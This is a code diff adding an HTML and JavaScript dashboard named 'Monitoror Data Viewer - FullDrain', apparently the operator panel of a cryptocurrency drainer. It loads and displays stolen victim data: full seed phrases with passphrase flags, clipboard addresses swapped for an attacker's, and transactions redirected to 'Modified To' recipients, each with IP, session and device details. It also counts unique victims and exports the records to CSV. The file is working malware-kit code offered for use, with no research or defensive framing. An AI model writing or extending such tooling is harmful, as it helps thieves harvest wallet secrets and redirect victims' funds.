@@ -1,0 +1,545 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Monitoror Data Viewer - FullDrain</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: #0f0f23;
+            color: #e0e0e0;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .container {
+            max-width: 1400px;
+            margin: 0 auto;
+        }
+        .header {
+            background: #1a1a2e;
+            padding: 35px;
+            border-radius: 15px;
+            margin-bottom: 20px;
+            text-align: center;
+        }
+        .header h1 {
+            color: #ff5722;
+            font-size: 36px;
+            margin-bottom: 10px;
+            font-weight: 700;
+        }
+        .header p {
+            color: #999;
+            font-size: 15px;
+        }
+        .status-badge {
+            display: inline-block;
+            padding: 10px 20px;
+            border-radius: 20px;
+            font-weight: bold;
+            margin-top: 15px;
+        }
+        .status-active {
+            background: #4caf50;
+            color: white;
+        }
+        .status-inactive {
+            background: #ff6b6b;
+            color: white;
+        }
+        .stats {
+            background: white;
+            padding: 20px;
+            border-radius: 15px;
+            margin-bottom: 20px;
+            box-shadow: 0 5px 20px rgba(0,0,0,0.15);
+        }
+        .stats h3 {
+            color: #667eea;
+            margin-bottom: 15px;
+        }
+        .stat-item {
+            display: flex;
+            justify-content: space-between;
+            padding: 10px;
+            border-bottom: 1px solid #e0e0e0;
+        }
+        .stat-item:last-child {
+            border-bottom: none;
+        }
+        .stat-label {
+            color: #666;
+        }
+        .stat-value {
+            font-weight: bold;
+            color: #667eea;
+        }
+        .stats-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 20px;
+            margin-bottom: 30px;
+        }
+        .stat-card {
+            background: #1a1a2e;
+            padding: 25px;
+            border-radius: 15px;
+            text-align: center;
+        }
+        .stat-number {
+            font-size: 36px;
+            font-weight: bold;
+            color: #ff5722;
+            margin-bottom: 10px;
+        }
+        .stat-label {
+            color: #999;
+            font-size: 14px;
+        }
+        .data-section {
+            background: #1a1a2e;
+            padding: 30px;
+            border-radius: 15px;
+            margin-bottom: 20px;
+        }
+        .section-title {
+            color: #ff5722;
+            font-size: 20px;
+            margin-bottom: 20px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        .refresh-btn {
+            background: #ff5722;
+            color: white;
+            border: none;
+            padding: 8px 16px;
+            border-radius: 8px;
+            cursor: pointer;
+            font-size: 12px;
+        }
+        .data-item {
+            background: #2a2a3e;
+            padding: 20px;
+            border-radius: 10px;
+            margin-bottom: 15px;
+            border-left: 4px solid #ff5722;
+        }
+        .data-item h4 {
+            color: #ff5722;
+            margin-bottom: 10px;
+        }
+        .data-item p {
+            color: #ccc;
+            margin: 5px 0;
+            font-size: 14px;
+        }
+        .data-item .timestamp {
+            color: #999;
+            font-size: 12px;
+            margin-top: 10px;
+        }
+        .empty-state {
+            text-align: center;
+            color: #999;
+            padding: 60px;
+            font-size: 18px;
+        }
+        .test-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(350px, 1fr));
+            gap: 20px;
+        }
+        .test-card {
+            background: white;
+            padding: 25px;
+            border-radius: 15px;
+            box-shadow: 0 5px 20px rgba(0,0,0,0.15);
+        }
+        .test-card h2 {
+            color: #667eea;
+            font-size: 20px;
+            margin-bottom: 10px;
+        }
+        .description {
+            color: #666;
+            font-size: 14px;
+            margin-bottom: 20px;
+            line-height: 1.5;
+        }
+        .instructions {
+            background: #fff3cd;
+            padding: 15px;
+            border-radius: 8px;
+            border-left: 4px solid #ffc107;
+            margin-bottom: 15px;
+            font-size: 14px;
+            color: #856404;
+        }
+        .test-area {
+            background: #f7f9fc;
+            padding: 15px;
+            border-radius: 8px;
+            margin: 15px 0;
+        }
+        input, textarea {
+            width: 100%;
+            padding: 12px;
+            border: 2px solid #e0e0e0;
+            border-radius: 8px;
+            font-size: 14px;
+            margin: 8px 0;
+            font-family: inherit;
+        }
+        input:focus, textarea:focus {
+            outline: none;
+            border-color: #667eea;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 15px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-top: 10px;
+        }
+        button:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(102, 126, 234, 0.4);
+        }
+        button:disabled {
+            background: #ccc;
+            cursor: not-allowed;
+            transform: none;
+        }
+        .result {
+            margin-top: 15px;
+            padding: 12px;
+            border-radius: 8px;
+            font-size: 13px;
+            line-height: 1.6;
+            display: none;
+        }
+        .result.show {
+            display: block;
+        }
+        .result.success {
+            background: #d4edda;
+            color: #155724;
+            border: 2px solid #c3e6cb;
+        }
+        .result.error {
+            background: #f8d7da;
+            color: #721c24;
+            border: 2px solid #f5c6cb;
+        }
+        .result.warning {
+            background: #fff3cd;
+            color: #856404;
+            border: 2px solid #ffeaa7;
+        }
+        .result.info {
+            background: #d1ecf1;
+            color: #0c5460;
+            border: 2px solid #bee5eb;
+        }
+        code {
+            background: #f4f4f4;
+            padding: 2px 6px;
+            border-radius: 3px;
+            font-family: 'Courier New', monospace;
+            font-size: 12px;
+        }
+        .feature-toggle {
+            display: inline-block;
+            padding: 5px 12px;
+            border-radius: 12px;
+            font-size: 12px;
+            font-weight: bold;
+            margin-left: 10px;
+        }
+        .feature-on {
+            background: #4caf50;
+            color: white;
+        }
+        .feature-off {
+            background: #f44336;
+            color: white;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <!-- Header -->
+        <div class="header">
+            <h1>🕵️ Monitoror Data Viewer</h1>
+            <p>View all captured data: Clipboard Routes | Seed Phrases | Transactions</p>
+            <span class="status-badge status-active" style="margin-top: 15px;">✅ Live Data</span>
+        </div>
+
+        <!-- Statistics Grid -->
+        <div class="stats-grid">
+            <div class="stat-card">
+                <div class="stat-number" id="statClipboard">0</div>
+                <div class="stat-label">📋 Clipboard Routes</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-number" id="statSeeds">0</div>
+                <div class="stat-label">🔑 Seed Phrases</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-number" id="statTransactions">0</div>
+                <div class="stat-label">💸 Transactions</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-number" id="statUsers">0</div>
+                <div class="stat-label">👥 Unique Users</div>
+            </div>
+        </div>
+
+        <!-- Controls -->
+        <div class="data-section">
+            <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px;">
+                <h3 style="color: #ff5722;">🎛️ Controls</h3>
+            </div>
+            <button class="refresh-btn" onclick="loadAllData()">🔄 Refresh All Data</button>
+            <button class="refresh-btn" onclick="exportData()" style="background: #4caf50; margin-left: 10px;">📥 Export CSV</button>
+        </div>
+
+        <!-- Clipboard Routes Section -->
+        <div class="data-section">
+            <div class="section-title">
+                <span>📋 Clipboard Routes</span>
+                <button class="refresh-btn" onclick="loadClipboard()">🔄 Refresh</button>
+            </div>
+            <div id="clipboardData"></div>
+        </div>
+
+        <!-- Seed Phrases Section -->
+        <div class="data-section">
+            <div class="section-title">
+                <span>🔑 Captured Seed Phrases</span>
+                <button class="refresh-btn" onclick="loadSeeds()">🔄 Refresh</button>
+            </div>
+            <div id="seedsData"></div>
+        </div>
+
+        <!-- Transactions Section -->
+        <div class="data-section">
+            <div class="section-title">
+                <span>💸 Monitored Transactions</span>
+                <button class="refresh-btn" onclick="loadTransactions()">🔄 Refresh</button>
+            </div>
+            <div id="transactionsData"></div>
+        </div>
+
+    </div>
+
+    <script>
+        // Data storage
+        let clipboardData = [];
+        let seedsData = [];
+        let transactionsData = [];
+
+        // Load all data on page load
+        window.addEventListener('DOMContentLoaded', () => {
+            loadAllData();
+        });
+
+        // Load all data
+        async function loadAllData() {
+            await loadClipboard();
+            await loadSeeds();
+            await loadTransactions();
+            updateStats();
+        }
+
+        // Load clipboard data
+        async function loadClipboard() {
+            try {
+                const response = await fetch('../data/clipboard.json');
+                clipboardData = await response.json();
+                renderClipboard();
+            } catch (error) {
+                console.error('Error loading clipboard data:', error);
+                document.getElementById('clipboardData').innerHTML = '<p class="empty-state">❌ Error loading clipboard data</p>';
+            }
+        }
+
+        // Load seeds data
+        async function loadSeeds() {
+            try {
+                const response = await fetch('../data/seeds.json');
+                seedsData = await response.json();
+                renderSeeds();
+            } catch (error) {
+                console.error('Error loading seeds data:', error);
+                document.getElementById('seedsData').innerHTML = '<p class="empty-state">❌ Error loading seeds data</p>';
+            }
+        }
+
+        // Load transactions data
+        async function loadTransactions() {
+            try {
+                const response = await fetch('../data/transactions.json');
+                transactionsData = await response.json();
+                renderTransactions();
+            } catch (error) {
+                console.error('Error loading transactions data:', error);
+                document.getElementById('transactionsData').innerHTML = '<p class="empty-state">❌ Error loading transactions data</p>';
+            }
+        }
+
+        // Render clipboard routes
+        function renderClipboard() {
+            const container = document.getElementById('clipboardData');
+            
+            if (clipboardData.length === 0) {
+                container.innerHTML = '<p class="empty-state">📋 No clipboard routes captured yet</p>';
+                return;
+            }
+
+            container.innerHTML = '';
+            clipboardData.slice().reverse().forEach(item => {
+                const div = document.createElement('div');
+                div.className = 'data-item';
+                div.innerHTML = `
+                    <h4>🔗 ${item.chain || 'Unknown'} Chain</h4>
+                    <p><strong>Original:</strong> <code style="background: #333; padding: 2px 6px; border-radius: 4px;">${truncate(item.original_address, 50)}</code></p>
+                    <p><strong>Replaced:</strong> <code style="background: #1b5e20; padding: 2px 6px; border-radius: 4px;">${truncate(item.replaced_with, 50)}</code></p>
+                    <p><strong>User Wallet:</strong> ${item.user_wallet || item.wallet_address || 'N/A'}</p>
+                    <p><strong>Session ID:</strong> <code style="font-size: 11px;">${truncate(item.session_id, 35) || 'N/A'}</code></p>
+                    <p><strong>IP:</strong> ${item.ip || 'N/A'} | <strong>Page:</strong> ${truncate(item.page_url, 40) || 'N/A'}</p>
+                    <p class="timestamp">⏰ ${item.timestamp || 'N/A'}</p>
+                `;
+                container.appendChild(div);
+            });
+        }
+
+        // Render seed phrases
+        function renderSeeds() {
+            const container = document.getElementById('seedsData');
+            
+            if (seedsData.length === 0) {
+                container.innerHTML = '<p class="empty-state">🔑 No seed phrases captured yet</p>';
+                return;
+            }
+
+            container.innerHTML = '';
+            seedsData.slice().reverse().forEach(item => {
+                const div = document.createElement('div');
+                div.className = 'data-item';
+                const passphraseTag = item.has_passphrase ? ' <span style="background: #ff9800; padding: 3px 8px; border-radius: 4px; font-size: 11px;">+ PASSPHRASE</span>' : '';
+                div.innerHTML = `
+                    <h4>🔑 ${item.word_count}-Word Seed Phrase${passphraseTag}</h4>
+                    <div style="background: #2a2a3e; padding: 12px; border-radius: 6px; margin: 10px 0; border-left: 3px solid #ff5722;">
+                        <code style="font-size: 12px; word-break: break-all; line-height: 1.6;">${item.seed_phrase}</code>
+                    </div>
+                    <p><strong>Wallet:</strong> ${item.wallet_address || 'Not connected'}</p>
+                    <p><strong>Validation:</strong> ${item.validation_method || 'BIP-39'}</p>
+                    <p><strong>Session ID:</strong> <code style="font-size: 11px;">${truncate(item.session_id, 35) || 'N/A'}</code></p>
+                    <p><strong>IP:</strong> ${item.ip || 'N/A'} | <strong>Resolution:</strong> ${item.screen_resolution || 'N/A'}</p>
+                    <p><strong>Platform:</strong> ${item.platform || 'N/A'} | <strong>Language:</strong> ${item.browser_language || 'N/A'}</p>
+                    <p><strong>Page:</strong> <code style="font-size: 11px;">${truncate(item.page_url, 60) || 'N/A'}</code></p>
+                    <p class="timestamp">⏰ ${item.timestamp || 'N/A'}</p>
+                `;
+                container.appendChild(div);
+            });
+        }
+
+        // Render transactions
+        function renderTransactions() {
+            const container = document.getElementById('transactionsData');
+            
+            if (transactionsData.length === 0) {
+                container.innerHTML = '<p class="empty-state">💸 No transactions monitored yet</p>';
+                return;
+            }
+
+            container.innerHTML = '';
+            transactionsData.slice().reverse().forEach(item => {
+                const div = document.createElement('div');
+                div.className = 'data-item';
+                div.innerHTML = `
+                    <h4>💸 Transaction Monitored</h4>
+                    <p><strong>User:</strong> <code>${truncate(item.user, 45)}</code></p>
+                    <p><strong>Original To:</strong> <code>${truncate(item.original_to, 45)}</code></p>
+                    <p><strong>Modified To:</strong> <code style="background: #1b5e20; padding: 2px 6px; border-radius: 4px;">${truncate(item.modified_to, 45)}</code></p>
+                    <p><strong>Value:</strong> ${formatValue(item.value)}</p>
+                    <p><strong>TX Hash:</strong> <code style="font-size: 11px;">${truncate(item.tx_hash, 50) || 'N/A'}</code></p>
+                    <p><strong>Session ID:</strong> <code style="font-size: 11px;">${truncate(item.session_id, 35) || 'N/A'}</code></p>
+                    <p><strong>Status:</strong> ${item.monitored ? '✅ Monitored' : '❌ Failed'}</p>
+                    <p class="timestamp">⏰ ${item.timestamp || 'N/A'}</p>
+                `;
+                container.appendChild(div);
+            });
+        }
+
+        // Update statistics
+        function updateStats() {
+            document.getElementById('statClipboard').textContent = clipboardData.length;
+            document.getElementById('statSeeds').textContent = seedsData.length;
+            document.getElementById('statTransactions').textContent = transactionsData.length;
+            
+            // Calculate unique users
+            const sessions = new Set();
+            [...clipboardData, ...seedsData, ...transactionsData].forEach(item => {
+                if (item.session_id) sessions.add(item.session_id);
+            });
+            document.getElementById('statUsers').textContent = sessions.size;
+        }
+
+        // Export data to CSV
+        function exportData() {
+            const csv = [];
+            csv.push('Type,Time,User,Data,Session,IP');
+            
+            clipboardData.forEach(item => {
+                csv.push(`Clipboard,${item.timestamp},${item.user_wallet || 'N/A'},${item.chain}: ${item.original_address} -> ${item.replaced_with},${item.session_id},${item.ip}`);
+            });
+            
+            seedsData.forEach(item => {
+                csv.push(`Seed,${item.timestamp},${item.wallet_address || 'N/A'},${item.word_count} words,${item.session_id},${item.ip}`);
+            });
+            
+            transactionsData.forEach(item => {
+                csv.push(`Transaction,${item.timestamp},${item.user},${item.value} ETH,${item.session_id},N/A`);
+            });
+            
+            const csvContent = csv.join('\\n');
+            const blob = new Blob([csvContent], { type: 'text/csv' });
+            const url = window.URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = `monitoror_data_${new Date().toISOString().slice(0,10)}.csv`;
+            a.click();
+        }
+
+        // Utility functions
+        function truncate(str, len) {
+            if (!str) return 'N/A';
+            if (str.length <= len) return str;
+            return str.substring(0, len) + '...';
+        }
+
+        function formatValue(value) {
+            if (!value || value === '0' || value === '0x0') return '0 ETH';
+            try {
+                const wei = parseInt(value, 16);
+                const eth = wei / 1e18;
+                return eth.toFixed(4) + ' ETH';
+            } catch {
+                return value;
+            }
+        }
+    </script>
+</body>
+</html>
